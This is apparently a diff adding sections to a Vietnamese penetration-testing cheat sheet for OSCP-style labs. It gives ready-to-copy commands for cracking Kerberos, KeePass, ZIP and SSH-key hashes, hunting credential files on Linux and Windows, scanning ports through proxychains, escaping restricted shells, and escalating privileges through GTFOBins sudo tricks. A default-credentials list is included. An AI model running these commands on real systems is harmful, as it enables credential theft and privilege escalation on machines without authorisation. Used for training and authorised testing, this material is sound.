+john --format=krb5tgs --wordlist=rockyou.txt kerb.txt     <span class="c-c"># Kerberoast</span>
+
+<span class="c-c"># Xem kết quả:</span>
+john --show hash.txt
+john --show --format=nt ntlm.txt
+<span class="c-c"># Kết quả lưu tại: ~/.john/john.pot</span>
+
+<span class="c-c"># ─── File cracking — extract hash trước ───</span>
+ssh2john id_rsa &gt; id_rsa.hash
+john --wordlist=rockyou.txt id_rsa.hash       <span class="c-c"># SSH private key</span>
+
+keepass2john db.kdbx &gt; kp.hash
+john --wordlist=rockyou.txt kp.hash           <span class="c-c"># KeePass</span>
+sed 's/^[^:]*://' kp.hash &gt; kp_hc.hash       <span class="c-c"># bỏ prefix cho hashcat</span>
+hashcat -m 13400 kp_hc.hash rockyou.txt
+
+zip2john file.zip &gt; zip.hash
+john --wordlist=rockyou.txt zip.hash          <span class="c-c"># dùng john (format phức tạp)</span>
+
+rar2john file.rar &gt; rar.hash &amp;&amp; john --wordlist=rockyou.txt rar.hash
+ansible2john vault &gt; vault.hash &amp;&amp; john --wordlist=rockyou.txt vault.hash</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+
+<div class="sub"><div class="stt">Lỗi hay gặp khi crack</div>
+<div class="tw"><table>
+<tr><th>Lỗi</th><th>Nguyên nhân</th><th>Fix</th></tr>
+<tr><td>Speed = 0 / No hashes loaded</td><td>File trống hoặc sai format</td><td>cat hash.txt kiểm tra</td></tr>
+<tr><td>Separator unmatched</td><td>Hash có prefix "user:" thừa</td><td><code>cut -d: -f2 hash.txt &gt; clean.txt</code></td></tr>
+<tr><td>john không ra kết quả</td><td>Auto-detect sai format</td><td>Thêm <code>--format=</code></td></tr>
+<tr><td>Token length exception</td><td>Hash bị cắt khi copy</td><td>Copy nguyên hash đầy đủ</td></tr>
+<tr><td>Kerberoast fail</td><td>Nhầm -m 13100 với -m 18200</td><td>$krb5tgs=13100, $krb5asrep=18200</td></tr>
+</table></div></div>
+</div></div>
+
+<!-- S25: KEEPASS / DEVOPS / FILE CRACK -->
+<div class="sec" id="s25">
+<div class="sh" onclick="tog(this)"><span class="si2">🗝️</span><h2>KeePass / DevOps Secrets / Bẻ Khóa File</h2><span class="bdg bb">Lab specific</span><span class="ti">▼</span></div>
+<div class="sb">
+<div class="al ad"><strong>QUAN TRỌNG:</strong> Phải sửa đúng định dạng hash trước khi crack! Crack sai format = không ra kết quả dù đúng wordlist. <strong>KHÔNG crack /etc/shadow</strong> (sha512crypt = quá chậm, tìm cách khác).</div>
+<div class="sub"><div class="stt">KeePass (.kdbx)</div>
+<pre><code><span class="c-c"># Tìm file KeePass trên toàn hệ thống</span>
+find / -name "*.kdbx" 2>/dev/null
+
+keepass2john database.kdbx > keepass.hash
+cat keepass.hash    <span class="c-c"># kiểm tra format: database:$keepass$2*...</span>
+john --wordlist=rockyou.txt keepass.hash
+hashcat -m 13400 keepass.hash rockyou.txt
+
+<span class="c-c"># Sau khi có master password → đọc entries</span>
+keepassxc-cli ls database.kdbx
+keepassxc-cli show database.kdbx "Entry Name" -s   <span class="c-c"># -s = show password</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">ZIP / RAR / 7z — Lưu ý format!</div>
+<pre><code>zip2john protected.zip > zip.hash
+john --wordlist=rockyou.txt zip.hash
+hashcat -m 13600 zip.hash rockyou.txt    <span class="c-c"># -m 13600 = ZIP</span>
+
+rar2john protected.rar > rar.hash
+john --wordlist=rockyou.txt rar.hash
+
+7z2john protected.7z > 7z.hash
+john --wordlist=rockyou.txt 7z.hash
+
+<span class="c-c"># SSH private key</span>
+ssh2john id_rsa > id_rsa.hash
+john --wordlist=rockyou.txt id_rsa.hash
+
+<span class="c-c"># ⚠️ Wordlist Windows CRLF → crack fail! Luôn convert:</span>
+dos2unix wordlist.txt    <span class="c-c"># hoặc: sed -i 's/\r//' wordlist.txt</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">Ansible Vault &amp; DevOps Secrets</div>
+<pre><code><span class="c-c"># Ansible Vault — file bắt đầu bằng $ANSIBLE_VAULT;1.1;AES256</span>
+find / -name "*.vault" -o -name "vault.yml" -o -name "*.yaml" 2>/dev/null | \
+  xargs grep -l "ANSIBLE_VAULT" 2>/dev/null
+
+ansible2john vault_file > vault.hash
+john --wordlist=rockyou.txt vault.hash
+hashcat -m 16900 vault.hash rockyou.txt
+
+<span class="c-c"># Giải mã vault sau khi có password</span>
+ansible-vault decrypt vault_file --ask-vault-pass
+ansible-vault view secret.yml --vault-password-file pass.txt
+
+<span class="c-c"># .env file (Laravel/Django/Node.js)</span>
+find / -name ".env" 2>/dev/null
+cat .env    <span class="c-c"># tìm: DB_PASS, APP_KEY, AWS_SECRET, API_KEY</span>
+
+<span class="c-c"># Docker registry creds (base64 encoded!)</span>
+cat ~/.docker/config.json
+echo "BASE64STRING" | base64 -d    <span class="c-c"># decode → user:pass</span>
+
+<span class="c-c"># Jenkins</span>
+find / -name "credentials.xml" 2>/dev/null    <span class="c-c"># Jenkins encrypted creds</span>
+
+<span class="c-c"># Tìm creds trong config files</span>
+grep -ri "password\|secret\|token\|key\|passwd" /etc/ /home/ /var/www/ /opt/ 2>/dev/null | \
+  grep -v "Binary\|#" | grep -v ".pyc"</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">Port Không Phổ Biến — Luôn Check!</div>
+<pre><code><span class="c-c"># Nmap hay phát hiện port lạ → đừng bỏ qua!</span>
+nmap -sV -p PORT IP    <span class="c-c"># detect service + version</span>
+nc IP PORT             <span class="c-c"># banner grabbing thủ công</span>
+curl http://IP:PORT; curl -k https://IP:PORT
+
+<span class="c-c"># Port lạ hay là:</span>
+<span class="c-c"># 5000  = Flask dev (debug mode = RCE!)</span>
+<span class="c-c"># 8080  = Tomcat / Jenkins / web ẩn</span>
+<span class="c-c"># 8888  = Jupyter Notebook (no-auth = RCE ngay!)</span>
+<span class="c-c"># 9200  = Elasticsearch (no-auth = dump all)</span>
+<span class="c-c"># 10000 = Webmin (admin panel)</span>
+<span class="c-c"># 27017 = MongoDB (no-auth = full access)</span>
+<span class="c-c"># 2375  = Docker API (exposed = host root!)</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div></div></div>
+
+<!-- S23: CHECKLIST -->
+<div class="sec" id="s23">
+<div class="sh" onclick="tog(this)"><span class="si2">📋</span><h2>Checklist Mỗi Máy</h2><span class="ti">▼</span></div>
+<div class="sb">
+<div style="display:grid;grid-template-columns:1fr 1fr;gap:16px">
+<div>
+<div class="stt">🔍 RECON</div>
+<ul class="cl">
+<li>nmap -p- đầy đủ → ghi tất cả ports</li>
+<li>nmap -sV -sC trên từng port</li>
+<li>nmap -sU --top-ports 20 (UDP!)</li>
+<li>Service enum chi tiết từng port</li>
+<li>Tìm CVE 2023+ → đọc PoC</li>
+</ul>
+<div class="stt" style="margin-top:12px">💥 KHAI THÁC</div>
+<ul class="cl">
+<li>Khai thác → shell</li>
+<li>Upgrade shell (python3 pty + stty raw)</li>
+<li>Lấy local.txt → screenshot NGAY!</li>
+</ul>
+</div>
+<div>
+<div class="stt">⬆️ PRIVESC</div>
+<ul class="cl">
+<li>Chạy linpeas.sh / winpeas.exe</li>
+<li>Linux: sudo -l, SUID, cron, docker/lxd</li>
+<li>Windows: whoami /priv, SAM backup, cmdkey</li>
+<li>Leo root/SYSTEM → screenshot NGAY!</li>
+</ul>
+<div class="stt" style="margin-top:12px">🏴 POST-EXPLOIT</div>
+<ul class="cl">
+<li>Dump TẤT CẢ creds (hash + cleartext)</li>
+<li>ip a / ipconfig → tìm subnet mới!</li>
+<li>Nếu subnet mới → đặt pivot NGAY</li>
+<li>Spray creds lên tất cả máy biết</li>
+<li>Lấy proof.txt → screenshot ngay!</li>
+</ul>
+</div>
+</div></div></div>
+
+
+<!-- S30: CREDENTIALS HUNTING -->
+<div class="sec" id="s30">
+<div class="sh" onclick="tog(this)"><span class="si2">🔍</span><h2>Credentials Hunting — Tìm File Nhạy Cảm</h2><span class="bdg" style="background:#0369a1;color:#fff">Post-Exploit</span><span class="ti">▼</span></div>
+<div class="sb">
+
+<div style="display:grid;grid-template-columns:1fr 1fr;gap:16px">
+<div>
+<div class="stt">🐧 Linux — Chỗ hay có nhất</div>
+<pre><code><span class="c-c"># Bash history — dev hay gõ nhầm pass</span>
+cat ~/.bash_history
+cat /home/*/.bash_history 2>/dev/null
+grep -i "pass\|ssh\|mysql\|curl.*-u" ~/.bash_history
+
+<span class="c-c"># /etc/ configs</span>
+cat /etc/mysql/debian.cnf          <span class="c-c"># MySQL user+pass plaintext!</span>
+cat /etc/mysql/my.cnf 2>/dev/null
+cat /etc/vsftpd.conf 2>/dev/null
+find /etc -name "*.conf" 2>/dev/null | xargs grep -li "password" 2>/dev/null
+
+<span class="c-c"># Home directory dotfiles</span>
+cat /home/*/.netrc 2>/dev/null     <span class="c-c"># FTP auto-login: machine host login USER password PASS</span>
+cat /home/*/.git-credentials 2>/dev/null  <span class="c-c"># git stored creds PLAINTEXT</span>
+cat /home/*/.ssh/id_rsa 2>/dev/null
+find /home -name "id_rsa" -o -name "*.pem" 2>/dev/null
+
+<span class="c-c"># Web app configs</span>
+find /var/www -name "wp-config.php" 2>/dev/null | xargs grep "DB_" 2>/dev/null
+find /var/www -name ".env" 2>/dev/null | xargs cat 2>/dev/null
+find /var/www -name "database.yml" -o -name "settings.py" -o -name "config.php" 2>/dev/null | \
+  xargs grep -i "pass\|secret" 2>/dev/null
+
+<span class="c-c"># /opt/, /tmp/ — app cài thêm + temp files</span>
+find /opt -name "*.conf" -o -name "*.xml" -o -name "*.yml" 2>/dev/null | \
+  xargs grep -li "password\|secret" 2>/dev/null
+find /tmp -type f 2>/dev/null | xargs grep -li "pass\|cred" 2>/dev/null
+
+<span class="c-c"># Process env vars — credentials passed via env</span>
+cat /proc/*/environ 2>/dev/null | tr '\0' '\n' | grep -i "pass\|key\|token\|secret"
+
+<span class="c-c"># One-liner quét hết</span>
+grep -rli "password\|passwd\|secret\|token\|api_key" \
+  /etc/ /home/ /var/www/ /opt/ /tmp/ /root/ 2>/dev/null | \
+  grep -v "Binary\|\.pyc\|\.png"</code><button class="cp" onclick="cp(this)">copy</button></pre>
+
+<div class="stt" style="margin-top:14px">🏢 Platform-Specific — Linux</div>
+<pre><code><span class="c-c"># === ZIMBRA (Mail Server) ===</span>
+cat /opt/zimbra/conf/localconfig.xml   <span class="c-c"># LDAP pass, MySQL pass, zimbra_server_hostname</span>
+su zimbra -c "zmlocalconfig -s zimbra_ldap_password"
+su zimbra -c "zmlocalconfig -s mysql_root_password"
+su zimbra -c "zmlocalconfig -s ldap_root_password"
+su zimbra -c "zmlocalconfig -s ldap_postfix_password"
+su zimbra -c "zmprov ga admin | grep -i pass"
+cat /opt/zimbra/.ssh/id_rsa 2>/dev/null   <span class="c-c"># Zimbra SSH key</span>
+find /opt/zimbra -name "*.cf" | xargs grep -i "pass" 2>/dev/null
+
+<span class="c-c"># === GITLAB ===</span>
+cat /etc/gitlab/gitlab.rb | grep -i "password\|secret\|token\|db_"
+cat /etc/gitlab/gitlab-secrets.json   <span class="c-c"># otp_key_base, db_key_base</span>
+grep "password:" /var/opt/gitlab/gitlab-rails/etc/database.yml
+
+<span class="c-c"># === CONFLUENCE / JIRA (Atlassian) ===</span>
+find /opt/atlassian -name "dbconfig.xml" 2>/dev/null | xargs cat
+find /opt/atlassian -name "confluence.cfg.xml" 2>/dev/null | xargs grep "password"
+find /var/atlassian -name "*.cfg.xml" 2>/dev/null | xargs grep -i "pass"
+
+<span class="c-c"># === NAGIOS / ZABBIX (Monitoring) ===</span>
+cat /usr/local/nagios/etc/nagios.cfg | grep -i "pass"
+cat /etc/zabbix/zabbix_server.conf | grep -i "DBPassword"
+cat /etc/zabbix/zabbix_agentd.conf | grep -i "pass"
+cat /usr/local/nagios/etc/htpasswd.users   <span class="c-c"># web UI credentials</span>
+
+<span class="c-c"># === ROUNDCUBE / POSTFIX / DOVECOT ===</span>
+cat /etc/roundcubemail/config.inc.php | grep -i "pass\|db_"
+cat /etc/postfix/sasl_passwd 2>/dev/null   <span class="c-c"># SMTP relay credentials!</span>
+cat /etc/dovecot/dovecot.conf | grep -i "pass"
+
+<span class="c-c"># === WORDPRESS / JOOMLA / DRUPAL ===</span>
+find /var/www -name "wp-config.php" | xargs grep "DB_"
+find /var/www -name "configuration.php" | xargs grep "password"   <span class="c-c"># Joomla</span>
+find /var/www -name "settings.php" | xargs grep "password"        <span class="c-c"># Drupal</span>
+
+<span class="c-c"># === GRAFANA ===</span>
+cat /etc/grafana/grafana.ini | grep -i "password\|secret"
+cat /var/lib/grafana/grafana.db   <span class="c-c"># SQLite — copy về Kali: sqlite3 → SELECT * FROM user</span>
+
+<span class="c-c"># === DOCKER / ANSIBLE / DEVOPS ===</span>
+cat ~/.docker/config.json 2>/dev/null   <span class="c-c"># registry creds (base64 → decode)</span>
+find / -name "*.vault" 2>/dev/null | xargs grep -l "ANSIBLE_VAULT"
+cat ~/.ansible/vault_password_file 2>/dev/null
+find / -name "docker-compose.yml" 2>/dev/null | xargs grep -i "password\|secret"
+
+<span class="c-c"># === OPENVPN ===</span>
+find /etc/openvpn -name "*.conf" -o -name "*.ovpn" 2>/dev/null | xargs grep -i "auth-user-pass\|password"
+cat /etc/openvpn/auth.txt 2>/dev/null   <span class="c-c"># plain text user:pass</span>
+
+<span class="c-c"># === JENKINS ===</span>
+find /var/lib/jenkins -name "credentials.xml" | xargs cat 2>/dev/null
+find /var/lib/jenkins -name "config.xml" | xargs grep -i "password" 2>/dev/null
+cat /var/lib/jenkins/secrets/initialAdminPassword 2>/dev/null</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+
+<div>
+<div class="stt">🪟 Windows — Chỗ hay có nhất</div>
+<pre><code><span class="c-c"># PowerShell history — hay nhất!</span>
+type C:\Users\*\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt
+
+<span class="c-c"># Registry AutoLogon (plaintext!)</span>
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"
+<span class="c-c"># → DefaultPassword = plaintext password</span>
+
+<span class="c-c"># Putty saved sessions</span>
+reg query "HKCU\Software\SimonTatham\PuTTY\Sessions" /s
+
+<span class="c-c"># VNC encrypted password (crack dc)</span>
+reg query "HKLM\SOFTWARE\RealVNC\WinVNC4" /v password
+reg query "HKLM\SOFTWARE\TightVNC\Server" /v Password
+
+<span class="c-c"># Search toàn bộ registry</span>
+reg query HKLM /f "password" /t REG_SZ /s 2>nul
+reg query HKCU /f "password" /t REG_SZ /s 2>nul
+
+<span class="c-c"># Unattend/Sysprep — Windows setup files</span>
+type C:\Windows\Panther\Unattend.xml 2>nul
+type C:\Windows\System32\sysprep\sysprep.xml 2>nul
+<span class="c-c"># Tìm: &lt;Password&gt;&lt;Value&gt;BASE64&lt;/Value&gt; → decode</span>
+
+<span class="c-c"># IIS / Web</span>
+Get-ChildItem C:\inetpub -Recurse -Include web.config,appsettings.json 2>$null | \
+  Select-String "password\|connectionString" -CaseSensitive:$false
+
+<span class="c-c"># XAMPP / WAMP</span>
+type C:\xampp\mysql\bin\my.ini 2>nul
+type C:\xampp\FileZillaFTP\FileZilla Server.xml 2>nul   <span class="c-c"># FTP users + pass</span>
+
+<span class="c-c"># FileZilla (rất hay lưu pass plaintext)</span>
+type C:\Users\*\AppData\Roaming\FileZilla\sitemanager.xml 2>nul
+type C:\Users\*\AppData\Roaming\FileZilla\recentservers.xml 2>nul
+
+<span class="c-c"># Saved credentials</span>
+cmdkey /list   <span class="c-c"># xem → runas /savecred để leo thang</span>
+
+<span class="c-c"># Sticky Notes — user hay ghi pass!</span>
+type "C:\Users\*\AppData\Local\Packages\Microsoft.MicrosoftStickyNotes_*\LocalState\plum.sqlite" 2>nul
+
+<span class="c-c"># KeePass databases</span>
+Get-ChildItem C:\Users -Recurse -Include *.kdbx,*.kdb 2>$null
+
+<span class="c-c"># Git credentials</span>
+type C:\Users\*\.git-credentials 2>nul
+
+<span class="c-c"># Scan files chứa keyword</span>
+findstr /si "password" C:\Users\*.txt C:\Users\*.xml C:\Users\*.ini 2>nul
+Get-ChildItem C:\Users,C:\inetpub,C:\xampp -Recurse `
+  -Include *.txt,*.xml,*.config,*.ini,*.yml,*.json -ErrorAction SilentlyContinue | `
+  Select-String -Pattern "password|secret|credential" -CaseSensitive:$false | `
+  Select Path,LineNumber,Line | Format-List</code><button class="cp" onclick="cp(this)">copy</button></pre>
+
+<div class="stt" style="margin-top:14px">🏢 Platform-Specific — Windows</div>
+<pre><code><span class="c-c"># === MSSQL ===</span>
+type "C:\Program Files\Microsoft SQL Server\*\MSSQL\DATA\*.conf" 2>nul
+Get-ChildItem "C:\Program Files\Microsoft SQL Server" -Recurse `
+  -Include *.ini,*.conf,*.xml -ErrorAction SilentlyContinue | `
+  Select-String "password" -CaseSensitive:$false
+
+<span class="c-c"># === IIS APPLICATION POOLS (service account passwords) ===</span>
+type C:\Windows\System32\inetsrv\config\applicationHost.config | findstr /i "password\|userName"
+
+<span class="c-c"># === PLESK / CPANEL ===</span>
+type "C:\Program Files\Parallels\Plesk\MySQLDBServer\data\mysql\user.MYD" 2>nul
+Get-ChildItem "C:\Program Files\Parallels\Plesk" -Recurse -Include *.conf,*.xml 2>$null | `
+  Select-String "password" -CaseSensitive:$false
+
+<span class="c-c"># === FILEZILLA SERVER ===</span>
+type "C:\Program Files\FileZilla Server\FileZilla Server.xml" 2>nul
+<span class="c-c"># Passwords hash type 0 = MD5, type 1 = SHA1, type 2 = plain!</span>
+
+<span class="c-c"># === WINSCP / MOBAXTERM ===</span>
+reg query "HKCU\Software\Martin Prikryl\WinSCP 2\Sessions" /s   <span class="c-c"># saved sessions + encrypted pass</span>
+<span class="c-c"># Giải mã WinSCP: github.com/anoopengsrc/winscp-crypt</span>
+type C:\Users\*\Documents\MobaXterm\MobaXterm.ini 2>nul   <span class="c-c"># saved passwords</span>
+
+<span class="c-c"># === GITLAB / JIRA / CONFLUENCE (Windows install) ===</span>
+Get-ChildItem "C:\Program Files\GitLab","C:\Atlassian" -Recurse `
+  -Include *.xml,*.yml,*.conf -ErrorAction SilentlyContinue | `
+  Select-String "password\|secret" -CaseSensitive:$false
+
+<span class="c-c"># === BACKUP FILES — hay bị quên ===</span>
+Get-ChildItem C:\ -Recurse -Include *.bak,*.old,*.backup,*.sql,*.dump `
+  -ErrorAction SilentlyContinue | Where-Object {$_.Length -gt 0}
+
+<span class="c-c"># === C:\TEMP, C:\WINDOWS\TEMP ===</span>
+Get-ChildItem C:\Temp,C:\Windows\Temp -ErrorAction SilentlyContinue | `
+  Where-Object {$_.Extension -in ".txt",".log",".ini",".xml",".bat",".ps1"}</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+</div>
+
+</div></div></div>
+
+<!-- S31: PYTHON PORT SCANNER -->
+<div class="sec" id="s31">
+<div class="sh" onclick="tog(this)"><span class="si2">🐍</span><h2>Python Port Scanner — Qua Tunnel / Proxychains</h2><span class="bdg" style="background:#16a34a;color:#fff">Pivoting</span><span class="ti">▼</span></div>
+<div class="sb">
+<div class="al ad" style="margin-bottom:12px"><strong>Tại sao dùng Python thay nmap?</strong> nmap SYN scan cần raw socket → không qua được SOCKS proxy. Python dùng TCP connect() hoàn toàn tương thích với proxychains/Chisel/Ligolo.</div>
+
+<div style="display:grid;grid-template-columns:1fr 1fr;gap:16px">
+<div>
+<div class="stt">🚀 Scanner nhanh — dùng hàng ngày</div>
+<pre><code><span class="c-c"># Lưu thành scan.py rồi chạy:</span>
+<span class="c-c"># proxychains python3 scan.py 192.168.100.5</span>
+<span class="c-c"># proxychains python3 scan.py 192.168.100.5 top</span>
+<span class="c-c"># proxychains python3 scan.py 192.168.100.5 1-65535</span>
+
+import socket, sys
+from concurrent.futures import ThreadPoolExecutor
+
+TOP_PORTS = [21,22,23,25,53,80,88,110,111,135,139,143,
+             389,443,445,465,587,636,993,995,1433,1521,
+             2049,3306,3389,5432,5900,5985,6379,8080,
+             8443,8888,9090,9200,27017]
+
+BANNER_PORTS = {21,22,25,80,110,143,443,3306,5432,6379,8080}
+
+def scan(host, port, timeout=2):
+    try:
+        s = socket.socket()
+        s.settimeout(timeout)
+        s.connect((host, port))
+        banner = ""
+        if port in BANNER_PORTS:
+            try: banner = s.recv(256).decode(errors='ignore').strip()[:60]
+            except: pass
+        s.close()
+        return port, True, banner
+    except:
+        return port, False, ""
+
+def main():
+    if len(sys.argv) < 2:
+        print("Usage: python3 scan.py HOST [top|1-1024|80,443,8080]")
+        sys.exit(1)
+    host = sys.argv[1]
+    arg  = sys.argv[2] if len(sys.argv) > 2 else "top"
+    if arg == "top":
+        ports = TOP_PORTS
+    elif "-" in arg:
+        s,e = arg.split("-"); ports = range(int(s), int(e)+1)
+    else:
+        ports = [int(p) for p in arg.split(",")]
+    print(f"[*] Scanning {host} ({len(ports)} ports)...")
+    workers = min(100, len(ports))
+    with ThreadPoolExecutor(max_workers=workers) as ex:
+        results = list(ex.map(lambda p: scan(host, p), ports))
+    open_ports = [(p,b) for p,ok,b in results if ok]
+    if not open_ports:
+        print("[-] No open ports found")
+    for p,b in sorted(open_ports):
+        print(f"[+] {p:5}/tcp  OPEN  {b}")
+
+if __name__ == "__main__":
+    main()</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div>
+<div class="stt">🌐 Subnet Sweep — tìm host UP trong subnet</div>
+<pre><code><span class="c-c"># Lưu thành sweep.py</span>
+<span class="c-c"># proxychains python3 sweep.py 192.168.100.0/24</span>
+<span class="c-c"># proxychains python3 sweep.py 192.168.100.0/24 22,80,445</span>
+
+import socket, sys
+from concurrent.futures import ThreadPoolExecutor
+from ipaddress import IPv4Network
+
+PROBE_PORTS = [22, 80, 135, 139, 443, 445, 3389, 8080]
+
+def probe(ip, ports, timeout=1):
+    for port in ports:
+        try:
+            s = socket.socket()
+            s.settimeout(timeout)
+            s.connect((str(ip), port))
+            s.close()
+            return str(ip), port
+        except: pass
+    return None, None
+
+def main():
+    if len(sys.argv) < 2:
+        print("Usage: python3 sweep.py 192.168.1.0/24 [ports]")
+        sys.exit(1)
+    subnet = sys.argv[1]
+    if len(sys.argv) > 2:
+        ports = [int(p) for p in sys.argv[2].split(",")]
+    else:
+        ports = PROBE_PORTS
+    hosts = list(IPv4Network(subnet, strict=False).hosts())
+    print(f"[*] Sweeping {subnet} ({len(hosts)} hosts, ports {ports})...")
+    with ThreadPoolExecutor(max_workers=50) as ex:
+        results = list(ex.map(lambda ip: probe(ip, ports), hosts))
+    found = [(ip,p) for ip,p in results if ip]
+    if not found:
+        print("[-] No hosts up")
+    for ip,p in found:
+        print(f"[+] {ip}  (port {p} open)")</code><button class="cp" onclick="cp(this)">copy</button></pre>
+
+<div class="stt" style="margin-top:14px">⚡ One-liners không cần file</div>
+<pre><code><span class="c-c"># Scan 1 host top ports (paste thẳng vào terminal)</span>
+proxychains python3 -c "
+import socket
+from concurrent.futures import ThreadPoolExecutor
+host='192.168.100.5'
+ports=[21,22,80,135,139,443,445,1433,3306,3389,5985,6379,8080,8443]
+def s(p):
+    try:
+        c=socket.create_connection((host,p),timeout=2); c.close(); return p
+    except: return None
+with ThreadPoolExecutor(50) as e:
+    [print(f'OPEN {p}/tcp') for p in e.map(s,ports) if p]
+"
+
+<span class="c-c"># Sweep subnet qua 1 port (ví dụ SMB 445)</span>
+proxychains python3 -c "
+import socket
+from concurrent.futures import ThreadPoolExecutor
+subnet='192.168.100'; port=445
+def s(i):
+    ip=f'{subnet}.{i}'
+    try: c=socket.create_connection((ip,port),timeout=1); c.close(); return ip
+    except: return None
+with ThreadPoolExecutor(50) as e:
+    [print(f'UP: {ip}') for ip in e.map(s,range(1,255)) if ip]
+"</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+</div>
+
+<div class="al aw" style="margin-top:12px;font-size:12.5px">
+<strong>Lưu ý khi dùng qua tunnel:</strong><br>
+• Ligolo-ng → <strong>KHÔNG cần proxychains</strong>, chạy trực tiếp<br>
+• Chisel/SSH SOCKS → phải thêm <code>proxychains</code> trước<br>
+• Timeout 2s = tốt cho LAN | Tăng lên 3-5s nếu tunnel chậm<br>
+• workers=50 ổn với tunnel | Giảm còn 20 nếu bị drop packets
+</div>
+</div></div></div>
+
+<!-- S28: KILL / RECOVERY -->
+<div class="sec" id="s28">
+<div class="sh" onclick="tog(this)"><span class="si2">🔧</span><h2>Kill / Recovery — Khi Mọi Thứ Bị Hỏng</h2><span class="bdg" style="background:#dc2626;color:#fff">Emergency</span><span class="ti">▼</span></div>
+<div class="sb">
+<div class="al ad"><strong>Không panic!</strong> Kill sạch process → restart. Tunnel/listener không tự nhớ state — cần setup lại từ đầu.</div>
+<div style="display:grid;grid-template-columns:1fr 1fr;gap:16px">
+<div>
+<div class="stt">🐧 Linux Kill Commands</div>
+<pre><code><span class="c-c"># Kill process đang giữ port (khi "port already in use")</span>
+fuser -k 4444/tcp      <span class="c-c"># kill TẤT CẢ trên port 4444</span>
+fuser -k 8989/tcp      <span class="c-c"># Chisel server port</span>
+ss -tlnp | grep 4444   <span class="c-c"># kiểm tra còn ai giữ không</span>
+
+<span class="c-c"># Kill theo tên process</span>
+pkill -f "chisel server"    <span class="c-c"># -f = match full command line</span>
+pkill -f "chisel client"
+pkill -9 -f chisel          <span class="c-c"># -9 = force kill</span>
+pkill -f "nc -lvnp"
+
+<span class="c-c"># Kill theo PID</span>
+pgrep -a chisel             <span class="c-c"># tìm PID + command</span>
+kill 1234                   <span class="c-c"># SIGTERM (graceful)</span>
+kill -9 1234                <span class="c-c"># SIGKILL (force)</span>
+
+<span class="c-c"># Kill SSH tunnel bị frozen</span>
+<span class="c-c"># Escape sequence: Enter → ~ → . (3 phím lần lượt)</span>
+kill $(ps aux | grep "ssh -[NfDLR]" | awk '{print $2}')
+
+<span class="c-c"># Khi proxychains bị treo giữa lệnh</span>
+Ctrl+Z     <span class="c-c"># background job</span>
+kill %1    <span class="c-c"># kill job số 1</span>
+jobs       <span class="c-c"># xem danh sách jobs</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div>
+<div class="stt">🪟 Windows Kill Commands</div>
+<pre><code><span class="c-c"># Tìm PID đang giữ port</span>
+netstat -ano | findstr :4444
+
+<span class="c-c"># Kill theo PID</span>
+taskkill /F /PID 1234        <span class="c-c"># /F = force</span>
+
+<span class="c-c"># Kill theo tên exe</span>
+taskkill /F /IM chisel.exe
+taskkill /F /IM nc.exe
+taskkill /F /IM shell.exe
+
+<span class="c-c"># Kill tất cả instance của exe</span>
+taskkill /F /IM chisel.exe /T  <span class="c-c"># /T = kill cả child process</span>
+
+<span class="c-c"># Restart listener sau khi kill</span>
+rlwrap nc -lvnp 4444   <span class="c-c"># restart ngay — target có thể gửi lại!</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+<div class="stt" style="margin-top:12px">📺 Screen/tmux — Tránh Mất Shell</div>
+<pre><code><span class="c-c"># Screen: session sống khi terminal đóng</span>
+screen -S oscp_shell   <span class="c-c"># tạo session</span>
+<span class="c-c"># Ctrl+A → D = detach (giữ shell sống)</span>
+screen -r oscp_shell   <span class="c-c"># reattach</span>
+screen -ls             <span class="c-c"># liệt kê sessions</span>
+
+<span class="c-c"># tmux (mạnh hơn screen)</span>
+tmux new -s oscp       <span class="c-c"># tạo session</span>
+<span class="c-c"># Ctrl+B → D = detach</span>
+tmux attach -t oscp    <span class="c-c"># reattach</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+</div></div></div>
+
+<!-- S29: TRICKS & QUICK WINS -->
+<div class="sec" id="s29">
+<div class="sh" onclick="tog(this)"><span class="si2">🃏</span><h2>Tricks &amp; Quick Wins</h2><span class="bdg" style="background:#059669;color:#fff">Tips</span><span class="ti">▼</span></div>
+<div class="sb">
+<div style="display:grid;grid-template-columns:1fr 1fr;gap:16px">
+<div>
+<div class="stt">🔑 Default Credentials (Thử Trước!)</div>
+<pre><code>admin:admin | admin:password | admin:123456
+root:root | root:toor | root:password
+administrator:password
+user:user | guest:guest | test:test
+
+Tomcat:  tomcat:tomcat | tomcat:s3cret
+Jenkins: admin:admin (check /var/lib/jenkins/secrets/initialAdminPassword)
+Grafana: admin:admin
+GitLab:  root:5iveL!fe
+Redis/MongoDB/Elasticsearch: không có password!</code><button class="cp" onclick="cp(this)">copy</button></pre>
+<div class="stt" style="margin-top:12px">🔒 Restricted Shell Escape (rbash)</div>
+<pre><code><span class="c-c"># Dấu hiệu: lệnh bị "command not allowed"</span>
+python3 -c 'import os; os.system("/bin/bash")'
+vi  → :!/bin/bash
+nano → Ctrl+R → Ctrl+X → bash
+ssh user@IP -t "bash --noprofile"
+<span class="c-c"># Fix PATH sau escape:</span>
+export PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin</code><button class="cp" onclick="cp(this)">copy</button></pre>
+<div class="stt" style="margin-top:12px">📋 GTFOBins Nhanh</div>
+<pre><code>sudo find   → sudo find . -exec /bin/sh \;
+sudo vim    → sudo vim -c ':!/bin/bash'
+sudo less   → sudo less /etc/passwd  rồi !bash
+sudo python3 → sudo python3 -c 'import os; os.system("/bin/bash")'
+sudo perl   → sudo perl -e 'exec "/bin/bash"'
+sudo awk    → sudo awk 'BEGIN {system("/bin/bash")}'
+<span class="c-c"># Tra đầy đủ: https://gtfobins.github.io/</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div>
+<div class="stt">🌐 Web Quick Tricks</div>
